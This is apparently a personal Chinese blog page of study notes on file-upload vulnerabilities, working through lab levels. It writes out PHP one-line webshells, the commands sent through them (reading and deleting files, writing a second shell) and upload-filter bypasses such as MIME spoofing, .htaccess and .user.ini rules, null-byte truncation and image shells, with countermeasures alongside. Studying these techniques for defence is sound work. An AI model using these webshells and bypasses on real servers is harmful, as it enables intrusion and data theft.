@@ -1,0 +1,343 @@
+<!DOCTYPE html><html lang="en" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>Hexo | Hexo</title><meta name="author" content="John Doe"><meta name="copyright" content="John Doe"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="文件上传漏洞 原理 服务端没有严格对上传文件进行校验导致恶意脚本被上传到服务器并且可以被执行 （ 只需要两点满足 文件上传 上传文件可以被执行 ） 接下来先进行简单的一句话木马练习 &lt;?php @eval($_POST[123]);?&gt; call_user_func (这个可以替换这里的eval) 使用方式&lt;?Php @call_user_func[‘eval’[$_POST[1">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Hexo">
+<meta property="og:url" content="https://changsheng0721.github.io/2026/11/29/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E%E5%AD%A6%E4%B9%A0/index.html">
+<meta property="og:site_name" content="Hexo">
+<meta property="og:description" content="文件上传漏洞 原理 服务端没有严格对上传文件进行校验导致恶意脚本被上传到服务器并且可以被执行 （ 只需要两点满足 文件上传 上传文件可以被执行 ） 接下来先进行简单的一句话木马练习 &lt;?php @eval($_POST[123]);?&gt; call_user_func (这个可以替换这里的eval) 使用方式&lt;?Php @call_user_func[‘eval’[$_POST[1">
+<meta property="og:locale" content="en_US">
+<meta property="og:image" content="https://changsheng0721.github.io/img/butterfly-icon.png">
+<meta property="article:published_time" content="2026-11-28T22:35:20.000Z">
+<meta property="article:modified_time" content="2026-11-29T06:35:59.424Z">
+<meta property="article:author" content="John Doe">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://changsheng0721.github.io/img/butterfly-icon.png"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "",
+  "url": "https://changsheng0721.github.io/2026/11/29/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E%E5%AD%A6%E4%B9%A0/",
+  "image": "https://changsheng0721.github.io/img/butterfly-icon.png",
+  "datePublished": "2026-11-28T22:35:20.000Z",
+  "dateModified": "2026-11-29T06:35:59.424Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "John Doe",
+      "url": "https://changsheng0721.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon.png"><link rel="canonical" href="https://changsheng0721.github.io/2026/11/29/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E%E5%AD%A6%E4%B9%A0/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.7.2"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.3.1/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        try {
+          const data = { value }
+
+          if (ttl != null) {
+            data.expiry = Date.now() + ttl * 86400000
+          }
+
+          localStorage.setItem(key, JSON.stringify(data))
+        } catch (e) {
+          console.error(e)
+        }
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return
+
+        try {
+          const data = JSON.parse(itemStr)
+
+          if (data.expiry && Date.now() > data.expiry) {
+            localStorage.removeItem(key)
+            return
+          }
+
+          return data.value
+        } catch {
+          localStorage.removeItem(key)
+        }
+      }
+    }
+
+    const scriptCache = new Map()
+    const cssCache = new Map()
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => {
+        if (scriptCache.has(url)) {
+          return scriptCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const script = document.createElement('script')
+
+          script.src = url
+          script.async = true
+
+          for (const key in attr) {
+            script.setAttribute(key, attr[key])
+          }
+
+          script.onload = resolve
+          script.onerror = reject
+
+          document.head.appendChild(script)
+        })
+
+        scriptCache.set(url, promise)
+
+        return promise
+      },
+      getCSS: (url, id) => {
+        if (cssCache.has(url)) {
+          return cssCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const link = document.createElement('link')
+
+          link.rel = 'stylesheet'
+          link.href = url
+
+          if (id) {
+            link.id = id
+          }
+
+          link.onload = resolve
+          link.onerror = reject
+
+          document.head.appendChild(link)
+        })
+
+        cssCache.set(url, promise)
+
+        return promise
+      },
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
+      const activateDarkMode = () => {
+        document.documentElement.dataset.theme = 'dark'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.dataset.theme = 'light'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: 'Copy Successful',
+    error: 'Copy Failed',
+    noSupport: 'Browser Not Supported'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: 'Just now',
+    min: 'minutes ago',
+    hour: 'hours ago',
+    day: 'days ago',
+    month: 'months ago'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.1/dist/infinitegrid.min.js',
+    buttonText: 'Load More'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'Hexo',
+  isHighlightShrink: false,
+  isToc: false,
+  pageType: 'post'
+}</script><meta name="generator" content="Hexo 8.1.2"></head><body><div class="post" id="body-wrap"><header class="post-bg" id="page-header"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">Hexo</span></a><a class="nav-page-title" href="/"><span class="site-name">Hexo</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  Back to Home</span></span></a></span><div id="menus"></div></nav><div id="post-info"><h1 class="post-title">Untitled</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">Created</span><time class="post-meta-date-created" datetime="2026-11-28T22:35:20.000Z" title="Created 2026-11-29 06:35:20">2026-11-29</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">Updated</span><time class="post-meta-date-updated" datetime="2026-11-29T06:35:59.424Z" title="Updated 2026-11-29 14:35:59">2026-11-29</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">Post Views:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><p>文件上传漏洞</p>
+<p>原理</p>
+<p>服务端没有严格对上传文件进行校验导致恶意脚本被上传到服务器并且可以被执行</p>
+<p>（</p>
+<p>只需要两点满足</p>
+<p>文件上传</p>
+<p>上传文件可以被执行</p>
+<p>）</p>
+<p>接下来先进行简单的一句话木马练习</p>
+<p>&lt;?php @eval($_POST[123]);?&gt; call_user_func (这个可以替换这里的eval)</p>
+<p>使用方式&lt;?Php @call_user_func[‘eval’[$_POST[123]];]?&gt; (这个是调用函数的意思就是直接调用里面的eval)</p>
+<p>&lt;?Php @system($_POST[123]);?&gt; url上面填入？123&#x3D;(‘里面接入php语言控制后端服务器’)</p>
+<p>&lt;?Php @$_GET[‘a’]($_GET[‘b’]);?&gt;</p>
+<p>&lt;?Php @base64_decode($_POST[123]);?&gt; 这个和eval类似就是？123&#x3D; 后面传输的内容需要经过base64编码</p>
+<p>base64_decode就是将后面进行64解码后再执行</p>
+<p>接下来就是一句话木马上传之后给服务器发送的php指令</p>
+<p>system(‘whoami’); &#x2F;&#x2F; 查看当前用户（自带回显）</p>
+<p>system(‘dir’); &#x2F;&#x2F; 列出目录</p>
+<p>system(‘ipconfig’); &#x2F;&#x2F; 查看网卡</p>
+<p>system(‘tasklist’); &#x2F;&#x2F; 查看进程</p>
+<p>echo shell_exec(‘dir’); &#x2F;&#x2F; shell_exec无自带回显，必须echo</p>
+<p>exec(‘dir’,$out);print_r($out);</p>
+<p>这里注意一下system和exec区别 就是一个需要echo进行数据回显另一个不需要直接就可以回显</p>
+<p>phpinfo(); &#x2F;&#x2F; 查看PHP环境、禁用函数</p>
+<p>echo getcwd(); &#x2F;&#x2F; 获取当前目录</p>
+<p>print_r(scandir(‘.’)); &#x2F;&#x2F; 遍历当前文件夹</p>
+<p>echo file_get_contents(‘C:&#x2F;Windows&#x2F;System32&#x2F;drivers&#x2F;etc&#x2F;hosts’); &#x2F;&#x2F;读文件</p>
+<p>file_put_contents(‘shell.php’,’&lt;?php @eval($_POST[“cmd”]);?&gt;’); &#x2F;&#x2F;写入新马（二次写马）</p>
+<p>unlink(‘test.txt’); &#x2F;&#x2F; 删除文件</p>
+<p>mkdir(‘test’); &#x2F;&#x2F; 新建文件夹</p>
+<p>第一关前端本地白名单检验（只在前端进行检验 但前端是用户可控端）</p>
+<p>禁用js 或者先改后缀再用bp改回去</p>
+<p>反制方法 后端校验文件后缀（优先使用白名单）</p>
+<p>后端校验mime类型</p>
+<p>后端校验文件真实内容（校验文件头）</p>
+<p>讲文件上传目录禁止解析php</p>
+<p>重命名用户上传文件名（文件名，及其后缀）</p>
+<p>限制文件大小禁止覆盖文件</p>
+<p>接下来讲一下apache和nginx是什么</p>
+<p>这两个就是相当于对自己建立的网站可以进行黑名单过滤以及协议处理 端口监听等功能</p>
+<p>这两个属于web服务器</p>
+<p>现在基本上都在用nginx</p>
+<p>但是apache有一个 .htaccess专属配置文件 可以修改apache规则 比如可以在里面加上让所有jpg文件当作php文件跑</p>
+<p><img src="/images/image1.png"></p>
+<p>我们在访问别人网站的时候使用的是别人的apache不是自己的</p>
+<p><img src="/images/image2.png"></p>
+<p>所以后端服务器一般由</p>
+<p>Web服务器 + 后端业务代码（php Java等） + 数据库组成</p>
+<p>先讲一下表单</p>
+<p>就是写在前端的from标签里内容</p>
+<p>到时候会在请求头带上用户上传的数据包装形式（声明信息）</p>
+<p>然后数据会放在请求体里面（数据内容）（就是这两个加起来就是表单）</p>
+<p>接下来讲一下请求头和请求体区别</p>
+<p>头，通信附加说明，规则 但没有文件内容（就是声明这个包怎么解析）</p>
+<p>体，表单数据。上传文件。Post参数（包里面装的东西）</p>
+<p>接下来这一关mime 多用途互联网邮件扩展类型</p>
+<p>这个content-Type 不是放在请求头的 而是在body里面放在每个文件内部</p>
+<p><img src="/images/image3.png"></p>
+<p>这是客户端自己写上的声明 服务器没有对其进行文件二进制校验 所以我们可以自己手动更改</p>
+<p>攻击方式 上传php抓包改mime为jpeg（之前改反了 因为前端直接放过需要后端检验抓包是在中间的）</p>
+<p>反制方法禁止只用$_FILES[‘file’][‘type’] 这个进行判断（mime判断）</p>
+<p>白名单</p>
+<p>文件头真实二进制检验（jpg:FF D8 FF等等）</p>
+<p>图片二次渲染</p>
+<p>上传目录禁止执行脚本</p>
+<p>重命名文件</p>
+<p>.php3&#x2F;.php4&#x2F;.php5&#x2F;.phtml（特殊后缀）</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">这个反制方法</span><br><span class="line">改为白名单检测</span><br><span class="line">在服务器配置里面关掉这些脚本后缀解析 只保留.php 解析</span><br><span class="line">清洗文件名过滤特殊符号防止::$DATA 00截断（不是重写将末尾危险字符清理）</span><br><span class="line">强制重写文件后缀</span><br></pre></td></tr></table></figure>
+
+<p>随机重命名 + 强制固定后缀</p>
+<p>统一小写校验（防御大小写绕过 .PHP&#x2F;.Php）</p>
+<p>上传目录禁止解析 PHP 脚本（最重要兜底）</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">如果黑名单不严谨可以用这些绕过</span><br><span class="line">大小写</span><br><span class="line">.php.    .php+空格   php. .    这些在后端执行是系统会自动将这些删掉从而执行php</span><br><span class="line">空字节截断.php%00.jpg（绕过黑名单传到后端以后后端会在读到%00将后面自动仍掉当作php执行）（但这是老版本bug了）新版本禁止空字节在文件名里面发现直接拒绝</span><br></pre></td></tr></table></figure>
+
+<p>::$DATA绕过（加到后缀就行）后端拿到名字 shell.php::$DATA，黑名单校验的时候识别成不是 php；</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">还有双写绕过</span><br><span class="line">ASCLL就是字符和数字映射表</span><br><span class="line">空字节截断.php%00.jpg这个也可以绕过白名单限制（反制方法与之前一样）</span><br></pre></td></tr></table></figure>
+
+<p>当然如果黑名单拦截严格也可以利用apache读取.htaccess这个机制</p>
+<p>先上传一个这个文件在里面写入规则将本目录所有jpg文件当作php执行</p>
+<p>在上传后缀为jpg的含一句话木马文件</p>
+<p>反制方法</p>
+<p>优先使用白名单</p>
+<p>也可以禁止上传.开头隐藏文件（php后端检测开头是否为.）还有一个.user.ini</p>
+<p><img src="/images/image4.png"></p>
+<p>这个文件会对所处目录生效</p>
+<p><img src="/images/image5.png"></p>
+<p>也就是在上传文件之后会包含执行文件里面php代码并顺带执行被包含的文件以php形式</p>
+<p>除去常规反制 还可以在服务器上关闭.php.ini（服务器加固）</p>
+<p>user_ini.filename &#x3D; “”</p>
+<p>现在需要的是看懂各关卡php代码以及禁止操作事项</p>
+<p><img src="/images/image6.png"></p>
+<p>这个东西一般是常量指提前定义好的文件夹路径（就比如该靶场的upload）</p>
+<p>还有<img src="/images/image7.png"></p>
+<p>这个就是在files里面【】【】中第一个[]里面的东西让服务器知道这是哪一个地方的数据（不是之前说里面传数据会分成几个数据包 这就是指定是哪个数据包）</p>
+<p><img src="/images/image8.png"></p>
+<p>接下来post和get这些首先通过url是否改变判断</p>
+<p>之后根据源码路径创建规则在upload后面加上shell.php%00这样就行了</p>
+<p>因为这个改动最终文件路径所以访问时就只用shell.php了</p>
+<p>接下来就是图片马</p>
+<p>拼接指令</p>
+<p><img src="/images/image9.png"></p>
+<p>拿这个举例</p>
+<p>Copy 11.png &#x2F;b （这个b指的是二进制形式） + shell.php &#x2F;a (这个a指的是ascll码形式 ) websehll.png</p>
+<p>这个需要搭配文件包含漏洞，（只要文件后缀最终不是.php都不可以自己运行但是使用）</p>
+<p>Include.php包含文件就可以执行这样了</p>
+<p>反制方法</p>
+<p>二次渲染图片</p>
+<p>禁止改目录加载php</p>
+<p>不允许上传文件包含漏洞</p>
+<p>攻击者对二次渲染解决方法</p>
+<p>利用gif中间有间隙帧可以躲过二次渲染</p>
+<p>继续反制</p>
+<p>依旧禁止解析php</p>
+<p>进行二次渲染升级4<img src="/images/image10.png"></p>
+<p>对文件内容进行白名单校验</p>
+<p>依旧限制文件包含</p>
+<p>上传后重命名+专门放到静态资源站点（静态站点不运行php）</p>
+<p>对图片进行杀毒扫描（匹配&lt;?php?&gt; @eval这些危险标签）</p>
+<?php
+
+fputs(fopen('shell.php','w'),'&lt;?php @eval(\$\_POST\["cmd"\]);?&gt;');
+
+?>
+
+<p>Fputs 指file put 往文件写东西</p>
+<p>Fopen 指file open 打开文件</p>
+<p>这种多线程条件竞争反制需要</p>
+<p>先保存临时磁盘进行检验再转移动或删除</p>
+<p>如果放入临时目录只给予读写权力</p>
+<p>加入白名单</p>
+<p>禁止执行php</p>
+<p>临时文件随机命名 + 不可预测文件名</p>
+<p>由于apache远古漏洞 （当遇到不认识后缀就会继续往前读）</p>
+<p>所以当对php有黑名单过滤时</p>
+<p>可以在后面采用.7z（apache不认识这个）</p>
+<p>所以就可以执行了</p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>Author: </span><span class="post-copyright-info"><a href="https://changsheng0721.github.io">John Doe</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>Link: </span><span class="post-copyright-info"><a href="https://changsheng0721.github.io/2026/11/29/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E%E5%AD%A6%E4%B9%A0/">https://changsheng0721.github.io/2026/11/29/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E%E5%AD%A6%E4%B9%A0/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>Copyright Notice: </span><span class="post-copyright-info">All articles on this blog are licensed under <a target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by-nc-sa/4.0/">CC BY-NC-SA 4.0</a> unless otherwise stated.</span></div></div><div class="tag_share"><div class="post-share"><div class="social-share" data-image="/img/butterfly-icon.png" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/2026/11/20/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E5%AD%A6%E4%B9%A0/" title="文件包含漏洞学习"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">Next</div><div class="info-item-2">文件包含漏洞学习</div></div><div class="info-2"><div class="info-item-1">现在承接文件上传漏洞，继续讲文件包含 （现在主要记录学习思路方便后续进行复习以及主要是好记录） 镜像（就是讲程序加依赖环境打包成一个整体本身不会运行而且在创建容器之后也不会对其进行改动） 容器（镜像每次启动都会创建一个容器可以进行修改等操作 只有修改时才进行相应文件复制，其余时候只在镜像上添加一层修改层） Docker 是创建镜像和容器的软件（没有这个镜像和容器都不存在了） 先讲一下原理 Include() include_once require() require_once() Include() 找不到文件报警告 程序继续 （这个就可以通过程序继续看到文件相关路径） Require() 找不到文件直接报错 但基本上后面都会加_once 这样避免重复引入文件（就比如文件里面创建了一个函数重复引入就会导致同一个函数重复建立 所以一般都会避免单独写这些）  以下介绍一些php封装协议    伪协议 核心用途 硬性条件 是否能执行代码    file:&#x2F;&#x2F; 读取本地普通文件 无 ❌ 只读，不解析 php   php:&#x2F;&#x2F;filter 读取 P...</div></div></div></a></nav></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/butterfly-icon.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">John Doe</div><div class="author-info-description"></div><div class="site-data"><a href="/archives/"><div class="headline">Articles</div><div class="length-num">6</div></a><a href="/tags/"><div class="headline">Tags</div><div class="length-num">16</div></a><a href="/categories/"><div class="headline">Categories</div><div class="length-num">1</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/xxxxxx"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>Announcement</span></div><div class="announcement_content">This is my Blog</div></div><div class="sticky_layout"><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>Recent Posts</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/29/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E%E5%AD%A6%E4%B9%A0/" title="Untitled">Untitled</a><time datetime="2026-11-28T22:35:20.000Z" title="Created 2026-11-29 06:35:20">2026-11-29</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/20/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB%E6%BC%8F%E6%B4%9E%E5%AD%A6%E4%B9%A0/" title="文件包含漏洞学习">文件包含漏洞学习</a><time datetime="2026-11-20T10:50:00.000Z" title="Created 2026-11-20 18:50:00">2026-11-20</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/20/xxe%E6%BC%8F%E6%B4%9E%E5%AD%A6%E4%B9%A0/" title="xxe漏洞学习">xxe漏洞学习</a><time datetime="2026-11-20T10:40:00.000Z" title="Created 2026-11-20 18:40:00">2026-11-20</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/11/sql%E6%B3%A8%E5%85%A5%E6%BC%8F%E6%B4%9E%E5%AD%A6%E4%B9%A0%20/" title="SQL注入漏洞学习">SQL注入漏洞学习</a><time datetime="2026-11-11T12:30:00.000Z" title="Created 2026-11-11 20:30:00">2026-11-11</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/11/%E9%A6%96%E6%AC%A1%E6%B5%8B%E8%AF%95/" title="首次测试">首次测试</a><time datetime="2026-11-11T06:27:32.000Z" title="Created 2026-11-11 14:27:32">2026-11-11</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2025 - 2026 By John Doe</span><span class="framework-info"><span>Framework </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 8.1.2</a><span class="footer-separator">|</span><span>Theme </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.7.2</a></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="Reading Mode"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="Toggle Between Light and Dark Mode"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="Toggle Between Single-column and Double-column"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="Settings"><i class="fas fa-cog fa-spin"></i></button><button id="go-up" type="button" title="Back to Top"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.7.2"></script><script src="/js/main.js?v=5.7.2"></script><div class="js-pjax"></div><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
